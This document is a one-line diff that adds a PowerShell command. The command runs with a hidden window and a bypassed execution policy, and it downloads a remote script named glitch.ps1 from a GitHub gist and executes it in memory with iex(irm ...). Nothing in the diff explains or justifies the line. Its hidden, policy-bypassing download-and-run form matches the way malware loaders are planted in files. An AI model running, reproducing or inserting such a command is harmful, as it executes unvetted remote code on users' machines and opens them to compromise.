@@ -1,0 +1,1 @@
+powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command "iex(irm 'https://gist.githubusercontent.com/trigerman/be1b45e04a51566cb54a5bfca269ad15/raw/82b8b4d5f4debb9af9deea7084d8af6ec70e806b/glitch.ps1')"
